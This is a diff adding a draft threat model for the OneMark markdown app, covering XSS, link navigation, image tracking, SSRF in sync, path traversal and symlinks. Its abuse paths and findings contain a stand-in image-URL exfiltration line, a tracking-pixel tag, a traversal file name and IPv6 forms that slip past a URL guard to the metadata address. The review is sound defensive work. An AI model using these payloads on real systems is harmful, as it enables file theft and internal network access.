@@ -1,0 +1,208 @@
+# OneMark threat model (Viewer and Notes modes)
+
+| Field | Value |
+|---|---|
+| Status | **Draft.** Assumptions A1 to A6 need author confirmation. |
+| Date | 2026-11-16 |
+| Ticket | `onemark-5bw.1` |
+| Method | Repo read plus two runtime probes (the sync URL guard, section 10). No exploit ran against the app itself. |
+| Scope | v0.1 code today, plus the Notes-mode surface that PRD v2 adds. Each row says "today" or "planned". |
+
+## 1. Executive summary
+
+OneMark opens files that an attacker may have written. That is the main risk. A hostile `.md` can try to run script, to track the reader, or to send the reader to a fake page. A hostile folder can try to make the app read or write outside it. Four layers hold today: the fail-closed sanitiser (ADR-0022, XSS corpus 93/93 on three engines), the URL policy, a strict CSP in the desktop build, and a Tauri filesystem scope limited to the picked folder.
+
+The review found six gaps. The **web build has no CSP**, so the sanitiser is its only layer (TM-001). A **link click navigates the app window** away from the app (TM-002). **Remote images leak the reader's IP and referrer** (TM-003). The **sync URL guard misses IPv4-mapped IPv6**, which I confirmed by running it (TM-004). **Storage joins file names with no check** (TM-005). **Symlink behaviour of the Tauri scope is untested** (TM-006). Notes mode raises the stakes of TM-005 and TM-006, because it adds rename, move, delete and recursive trees.
+
+## 2. Scope and assumptions
+
+**In scope:** `packages/renderer`, `packages/storage`, `packages/sync`, `apps/web/src`, `src-tauri`, `.github/workflows`, and the planned Notes-mode file operations.
+
+**Out of scope:** the marketing site (`apps/marketing`), design tokens, the benchmark harness, and mobile builds (no code yet; see `onemark-m10.2`).
+
+| # | Assumption | Effect if wrong |
+|---|---|---|
+| A1 | The user opens `.md` files and folders from sources they do not fully trust (cloned repos, downloads, email). | If the user only opens their own notes, TM-001 to TM-003 drop one level. |
+| A2 | There is no server. The app makes no network call except remote images, and sync if the user turns it on (ADR-0018, PRD 5.3). | A first-party server adds a whole new model. |
+| A3 | Desktop is not App-Store sandboxed in v1 (`tauri-folder-storage.ts` header). The app runs with the user's full OS rights. | A sandbox would shrink TM-005 and TM-006. |
+| A4 | Sync adapters are not wired into the UI today. Checked by `grep`: only `packages/sync` itself names `@onemark/sync`. Neither `apps/web` nor `src-tauri` imports it. | If they are wired, TM-004 rises to high. |
+| A5 | The author is the only person who signs releases. No update channel exists yet (`onemark-m10.6`). | An updater adds a signing and rollback surface. |
+| A6 | Remote images stay allowed (PRD 5.3 names them as the one permitted network use). | If the author blocks them by default, TM-003 closes. |
+
+**Open questions that change ranking** (also in section 12): Q-A (A1), Q-B (A4), Q-C (A6).
+
+## 3. System model
+
+### Primary components
+
+- **Engine:** `comrak` in Rust, as WASM on web and native in the shell. Parses untrusted markdown to an AST. (`crates/onemark-engine`, `crates/onemark-wasm`)
+- **Renderer:** TypeScript. AST to HTML, then DOMPurify, then KaTeX and Mermaid hydration. (`packages/renderer/src/safe.ts`, `sanitize.ts`, `url-policy.ts`, `mermaid.ts`)
+- **Web app:** one page, CodeMirror editor, preview pane filled through `innerHTML` after sanitising. (`apps/web/src/workspace.ts:84`)
+- **Storage:** memory, OPFS (web), a folder through the Tauri `dialog` and `fs` plugins (desktop). (`packages/storage`, `apps/web/src/tauri-folder-storage.ts`)
+- **Tauri shell:** two commands (`greet`, `parse_markdown`), plugins `dialog` and `fs`, one capability file, one CSP. (`src-tauri/src/lib.rs`, `src-tauri/capabilities/default.json`, `src-tauri/tauri.conf.json`)
+- **Sync (not wired, A4):** WebDAV adapter, URL guard, two-way engine. (`packages/sync/src`)
+- **CI and deploy:** GitHub Actions, GitHub Pages. (`.github/workflows/ci.yml`, `deploy.yml`)
+
+### Data flows and trust boundaries
+
+- **Hostile file or folder → storage → engine.** Bytes: UTF-8 markdown, file names. Channel: Tauri `fs` plugin (desktop), OPFS or drop (web). Guarantee: desktop scope is limited to the picked folder at runtime. No size limit, no name check, no symlink check in app code.
+- **Engine → renderer → preview pane.** Bytes: AST, then HTML. Channel: in-process, worker for parse and render, main thread for sanitising. Guarantee: allowlist sanitiser, URL policy forced on, fail-closed on a weak DOM. KaTeX and Mermaid output is added after the sanitiser.
+- **Webview → Rust shell (IPC).** Bytes: `parse_markdown(source)`, `greet(name)`, plugin calls. Channel: Tauri IPC. Guarantee: capability `default` for window `main`. No `remote` origins listed.
+- **Webview → fs plugin → disk.** Bytes: paths, file text. Guarantee: scope from the dialog pick. Permissions include `write-text-file` and `remove`.
+- **Webview → internet.** Bytes: image requests (desktop CSP allows `https:`), link navigation (no guard), sync requests (CSP `connect-src 'self'` blocks them in the shell today).
+- **CI → Pages.** Bytes: built site. Guarantee: bundle budget gate. No audit step.
+
+#### Diagram
+
+```mermaid
+flowchart LR
+  subgraph Untrusted
+    F["Hostile md or folder"]
+    R["Remote image host"]
+    L["External link target"]
+    S["Sync server"]
+  end
+  subgraph App_webview
+    E["Engine WASM"]
+    P["Sanitiser and renderer"]
+    V["Preview pane"]
+    St["Storage layer"]
+  end
+  subgraph Native_shell
+    T["Tauri IPC and fs scope"]
+  end
+  D["User disk"]
+  F --> St
+  St --> E
+  E --> P
+  P --> V
+  V --> R
+  V --> L
+  St --> T
+  T --> D
+  St --> S
+```
+
+## 4. Assets and security objectives
+
+| Asset | Why it matters | Objective |
+|---|---|---|
+| User documents in the picked folder | The product's whole value. Loss or silent change is the worst outcome. | I, A, C |
+| Files outside the picked folder | The user did not offer them (`~/.ssh`, shell rc files). | C, I |
+| Reader's IP, referrer, reading habits | A hostile page can learn who opens it and when. | C |
+| App window trust | The reader believes the app chrome is OneMark. | I |
+| Sync credentials (bearer, basic) | Held in memory per session (`packages/sync/src/types.ts`). | C |
+| Release pipeline and dependencies | One bad dependency reaches every user. | I |
+| Local network and cloud metadata | Reachable if a URL guard fails. | C |
+
+## 5. Attacker model
+
+### Capabilities
+
+- Writes any markdown, HTML, front matter, file name, symlink, or folder layout the user later opens (A1).
+- Hosts a remote image or a link target, and can log requests to it.
+- Controls a sync server the user points the app at, or a DNS name the user types (A4).
+- Publishes or compromises a dependency.
+
+### Non-capabilities
+
+- No code runs on the user's machine before the user opens the content.
+- The attacker cannot change the user's installed app or the Tauri capability file.
+- No account system exists, so there is no cross-user access.
+- The attacker cannot read the user's disk without a bug in the sanitiser, the scope, or a symlink rule.
+
+## 6. Entry points and attack surfaces
+
+| Surface | How reached | Boundary | Notes | Evidence |
+|---|---|---|---|---|
+| Markdown body | Open, drop, paste, folder list | file → engine | Parsed by comrak, no size cap. | `apps/web/src/main.ts` (drop, paste handlers) |
+| Raw HTML in markdown | Inside the body | file → sanitiser | Allowlist plus URL policy. | `packages/renderer/src/sanitize.ts` `ALLOWED_TAGS` |
+| Preview `innerHTML` | After sanitising | renderer → DOM | Only sink found for document content. | `apps/web/src/workspace.ts:84,87` |
+| KaTeX and Mermaid output | After sanitising | renderer → DOM | `trust:false`, `securityLevel:'strict'`. | `safe.ts` `hydrateMath`, `mermaid.ts` |
+| Links | Click in preview | webview → internet | No `rel`, no `target`, no click handler. | `html.ts:499` |
+| Images | Render | webview → internet | CSP `img-src` allows `https:`. | `tauri.conf.json` CSP |
+| File names | Drop, folder list, sync pull | name → path | `joinPath` does no check. | `tauri-folder-storage.ts` `joinPath` |
+| Folder contents and symlinks | Picker | disk → app | Scope follows the picker. Symlink rule unverified. | `capabilities/default.json` |
+| Tauri commands | Any script in the webview | webview → Rust | `greet`, `parse_markdown`. | `src-tauri/src/lib.rs` |
+| Sync URL | User types it | app → internet | String-based guard. | `packages/sync/src/url.mjs` |
+| PROPFIND reply | Sync server | server → app | Regex parse, names go to local `put`. | `packages/sync/src/webdav.mjs` `parsePropfind` |
+| File association launch | OS "Open with" | OS → app | Declared, handler not built. | `tauri.conf.json` `fileAssociations` |
+| CI and deploy | Push, pull request | repo → Pages | No audit, tag-pinned actions. | `.github/workflows/ci.yml` |
+
+## 7. Top abuse paths
+
+1. **Steal and wipe through a sanitiser bypass.** Attacker finds a mutation-XSS payload → user opens the file → script runs in the webview → script reads files in scope through `fs` → sends them out as `new Image().src='https://evil/?d=…'` (CSP allows it) → script calls `remove` on the same files. Impact: loss and leak of the whole picked folder. On web, the same payload runs with no CSP.
+2. **Fake sign-in inside the app.** README contains a normal link → user clicks → the app window loads the attacker's page, which copies the look of a sign-in → user types a password into what looks like the app.
+3. **Track the reader.** Document holds `<img src="https://evil/p.gif?id=1">` → each open sends the IP and referrer → attacker learns when and where the file was read.
+4. **Metadata read through sync.** Attacker gives the user a sync URL `http://[::ffff:169.254.169.254]/` → guard passes → app sends a request to the cloud metadata service → reply text is imported as a "document". Needs sync wired in (A4).
+5. **Write outside the folder through a name.** Hostile WebDAV server lists `..\..\autorun.md` → the engine calls `local.put` with that name → on Windows `joinPath` builds a path above the root. Needs sync wired in, and a scope that does not block it.
+6. **Overwrite through a symlink.** Cloned repo holds `README.md -> ~/.zshrc` → user opens it, edits, saves → `writeTextFile` follows the link and rewrites a shell rc file. Fails only if the Tauri scope resolves links (unverified).
+7. **Freeze the app.** Folder holds a 500 MB `.md`, or 100000 files → `list()` and `read()` run with no cap → the UI hangs or the worker runs out of memory.
+8. **Poison a dependency.** A new `pnpm install` pulls a bad patch release of a renderer dependency → CI has no audit → the Pages deploy ships it.
+
+## 8. Threat model table
+
+| ID | Threat source | Prerequisites | Threat action | Impact | Impacted assets | Existing controls (evidence) | Gaps | Recommended mitigations | Detection ideas | Likelihood | Impact severity | Priority |
+|---|---|---|---|---|---|---|---|---|---|---|---|---|
+| TM-001 | Hostile `.md` | User opens it. A sanitiser or Mermaid or KaTeX bypass exists. | Script runs in the webview, reads and deletes files in scope, leaks them through image URLs. | Loss and leak of the folder. | Documents, reader privacy | Allowlist, `FORBID_*`, URL policy, fail-closed (`sanitize.ts`). XSS corpus 93/93 on WebKit, Chromium, Gecko (`ci.yml` `browser-security`). Desktop CSP `script-src 'self'`. | **Web build has no CSP** (`apps/web/index.html`). KaTeX and Mermaid output is added after the sanitiser. Desktop CSP still allows `img-src https:` as an exfil channel. `fs:allow-remove` and `write` are always on. | Meta CSP on web (`onemark-5bw.8`). Narrow fs permissions per mode, and ask before `remove` (`onemark-5bw.2`). Fuzz the sanitiser (`onemark-5bw.3`). Block remote images by default for untrusted folders (`onemark-5bw.7`). | A CSP report in dev builds. A CI test that fails if a new post-sanitiser sink appears. | Low | High | **high** |
+| TM-002 | Hostile link | User clicks a link. | The app window navigates to an attacker page. | Phishing inside app chrome. No way back. | App window trust | URL policy limits schemes to `http`, `https`, `mailto` (`url-policy.ts`). No IPC for remote origins (no `remote` key in `default.json`; behaviour to verify). | No click handler, no `rel`, no `on_navigation` guard (`html.ts:499`). | Delegated click handler, open in the OS browser, add `rel="noopener noreferrer"`, block in-webview navigation (`onemark-5bw.6`). | Log blocked navigations in dev builds. | High | Medium | **medium** |
+| TM-003 | Hostile document or image host | User opens it. A5 holds. | Image request leaks IP, time, and referrer. | Reader tracking. | Reader privacy | Image scheme limit, no `data:image/svg+xml` (`url-policy.ts`). | No `referrerpolicy`, no block option. | `referrerpolicy="no-referrer"` on every `img`. Setting to block remote images. Decide default (Q-C). (`onemark-5bw.7`) | None possible without a server. State the limit in docs. | High | Low | **medium** |
+| TM-004 | Hostile sync URL or server | A4 is false. User enters a URL. | Request reaches a private or metadata host. Basic auth can go over plain `http:`. | Internal read, credential leak. | Local network, sync credentials | `assertSafeRemoteUrl` blocks IPv4 private ranges, `localhost`, IPv6 `::1`, `fe80`, `fc00` (`url.mjs`). Desktop CSP `connect-src 'self'` blocks it today. | **Verified bypass:** `[::ffff:127.0.0.1]`, `[::ffff:169.254.169.254]`, `[::127.0.0.1]`, `[64:ff9b::7f00:1]`, `foo.localhost` all pass. No DNS check. The comment says Basic auth is over https only, but the guard allows `http:`. | Test IPv4-embedded IPv6. Refuse `*.localhost`. Resolve-then-check on the Rust side. Require `https:` when credentials are set. (`onemark-5bw.5`) | Unit test per address form. | Low | High | **medium** (high once sync ships) |
+| TM-005 | Hostile name (sync server, future rename UI) | A4 is false, or Notes-mode file ops exist. | Name with `..`, `\`, drive letter or NUL reaches `joinPath`. | Write outside the root. | Files outside the folder | Tauri scope (runtime). `.md` suffix filter on listings. | `joinPath` has no validation. `parsePropfind` decodes `%5C` and `%2F` before use. | One validator in the storage contract. Re-check the canonical path inside root in Rust. (`onemark-g61.8`) | Reject and log. Property test with hostile names. | Low | High | **medium** |
+| TM-006 | Hostile folder with symlinks | User opens it, then edits and saves a linked file. | Read or write follows a link out of the folder. | Overwrite of rc files, key read. | Files outside the folder | Tauri scope from the dialog pick. | Whether scope resolves symlinks is **not tested** on any OS. v2 recursive tree widens scope. | Test on macOS, Windows, Linux. Canonicalise and compare to root in Rust. Show a marker on linked files, refuse writes through links. (`onemark-g61.8`) | Fixture with a link to a temp file outside root; CI asserts no change. | Medium | High | **high** (unverified) |
+| TM-007 | Hostile folder or file | User opens it. | Huge file, many files, deep nesting, invalid UTF-8. | Hang or crash. | Availability | Worker parse, chunked sanitising (ADR-0023), robustness suite for nesting. | No read size cap. `list()` stats every file one by one. | Size cap with a clear message. Paged `readDir`. Fixtures (`onemark-xhu.6`, `onemark-7et.4`). | Perf budgets for the new surfaces. | Medium | Low | **medium** |
+| TM-008 | Dependency or CI | A package or action is compromised. | Bad code reaches the build and Pages. | Every user affected. | Pipeline, all assets | `pnpm install --frozen-lockfile`, pinned toolchain `1.97.1`, deploy `permissions` set (`deploy.yml`). | No `cargo audit`, `cargo deny`, `pnpm audit`, no fuzz. Actions pinned by tag, not SHA. `ci.yml` has no `permissions:` block. No SBOM. No `dependabot.yml` or `renovate.json`. | Add audit jobs (`onemark-5bw.3`). Pin by SHA, set `permissions: contents: read` (`onemark-5bw.4`). | Dependabot or Renovate alerts. | Medium | High | **medium** |
+| TM-009 | App bug, or external change | User edits while a file changes on disk or the app dies mid-write. | Direct `writeTextFile`, no temp file and rename. | Lost or half-written note. | Documents | Watcher reloads only a clean tab (`main.ts`). Save is on request. | No atomic write, no recovery file, no conflict prompt. | Temp file then rename, journal for crash recovery, ask on dirty conflict (`onemark-76u.5`, `onemark-g61.5`). | Kill-test in E2E (PRD v2 metric). | Medium | Medium | **medium** |
+| TM-010 | Any script in the webview | TM-001 succeeds, or a dev build ships. | Calls `greet` or `parse_markdown` directly. | Small: `parse_markdown` is pure. `greet` is a debug leftover. | None direct | Commands are few and pure (`lib.rs`). | `greet` is registered in release builds. | Remove `greet`. Gate new commands behind a per-command capability. (`onemark-5bw.2`) | Review of `generate_handler!` in CI. | Low | Low | **low** |
+
+## 9. Criticality calibration
+
+| Level | Meaning for OneMark | Examples |
+|---|---|---|
+| **Critical** | An attacker's file runs code, or reads or writes outside the folder, with no user step beyond opening it. | A sanitiser bypass that runs script on desktop. A scope bug that lets a file name write to `~/`. A signed release with injected code. |
+| **High** | The same outcome needs one more weak condition, or the loss is the whole folder. | TM-001 as scoped today. TM-006 until tested. Script that runs on web with no CSP and no fs. |
+| **Medium** | The reader is tracked, misled, or loses recent work. No code runs. | Remote image tracking. A link that replaces the app window. A half-written save. |
+| **Low** | Needs control the attacker lacks, or the effect is cosmetic. | A debug command left in. A hostile file name that only breaks the tree view. |
+
+## 10. Evidence and checks run
+
+- I ran `assertSafeRemoteUrl` against 12 URL forms on 2026-11-16. Refused: `2130706433`, `0x7f.1`, `127.1`, `LOCALHOST.`. **Allowed:** `[::ffff:127.0.0.1]`, `[::ffff:169.254.169.254]`, `[::ffff:7f00:1]`, `[::127.0.0.1]`, `[64:ff9b::7f00:1]`, `foo.localhost`, `printer.local`, `localtest.me`. The last two depend on DNS, so I list them as a known limit, not a bug.
+- I read the full CSP, the capability file, the Rust shell, the sanitiser, the URL policy, the Mermaid and KaTeX hooks, the storage adapter, the sync URL guard, the WebDAV adapter, and both workflows.
+- I did **not** run the app, test the Tauri scope against symlinks, fuzz anything, or check dependency versions for known advisories.
+
+## 11. Focus paths for security review
+
+| Path | Why it matters | Related IDs |
+|---|---|---|
+| `packages/renderer/src/sanitize.ts` | The single control against XSS. | TM-001 |
+| `packages/renderer/src/safe.ts` | Adds KaTeX output after the sanitiser. | TM-001 |
+| `packages/renderer/src/mermaid.ts` | Writes SVG with `innerHTML` after the sanitiser. | TM-001 |
+| `packages/renderer/src/html.ts` | Emits links and images. | TM-002, TM-003 |
+| `packages/renderer/src/url-policy.ts` | Scheme rules for links and images. | TM-002, TM-003 |
+| `apps/web/src/workspace.ts` | The `innerHTML` sink and the save path. | TM-001, TM-009 |
+| `apps/web/index.html` | No CSP on web. | TM-001 |
+| `apps/web/src/tauri-folder-storage.ts` | `joinPath`, no name check, direct write. | TM-005, TM-006, TM-009 |
+| `src-tauri/capabilities/default.json` | `write` and `remove` always on. | TM-001, TM-006 |
+| `src-tauri/tauri.conf.json` | CSP, file associations. | TM-001, TM-003 |
+| `src-tauri/src/lib.rs` | Command list, plugin setup, no navigation guard. | TM-002, TM-010 |
+| `packages/sync/src/url.mjs` | SSRF guard with a verified bypass. | TM-004 |
+| `packages/sync/src/webdav.mjs` | Remote names, auth header. | TM-004, TM-005 |
+| `.github/workflows/ci.yml` | No audit, tag-pinned actions. | TM-008 |
+
+## 12. Open questions for the author
+
+| # | Question | Changes |
+|---|---|---|
+| Q-A | Do you open `.md` files from sources you do not trust (clones, downloads)? | A1: TM-001 to TM-003 stay as ranked, or drop one level. |
+| Q-B | Will sync ship in the first Notes release, or later? | A4: TM-004 and TM-005 rise to high if sync ships first. |
+| Q-C | Should remote images load by default? | A6: TM-003 closes if the default is "blocked". |
+
+I did not wait for answers before writing this draft. The assumptions above are the ones I used. Priorities marked "unverified" depend on tests that nobody has run yet.
+
+## 13. Quality check
+
+- [x] Every entry point in section 6 appears in a threat or in a stated non-issue. File association launch has no threat row yet because the handler does not exist. Add one when `onemark-m10.5` starts.
+- [x] Each trust boundary in section 3 appears in at least one threat.
+- [x] Runtime, CI, and tests are kept apart. Tests and the benchmark harness are out of scope.
+- [x] The user did not clarify assumptions. Section 2 states them, and section 12 lists what would change.
+- [x] Mitigations are mapped to beads: yes for all rows. New beads are `onemark-5bw.5` to `.8`, `onemark-g61.8`, `onemark-xhu.6`.
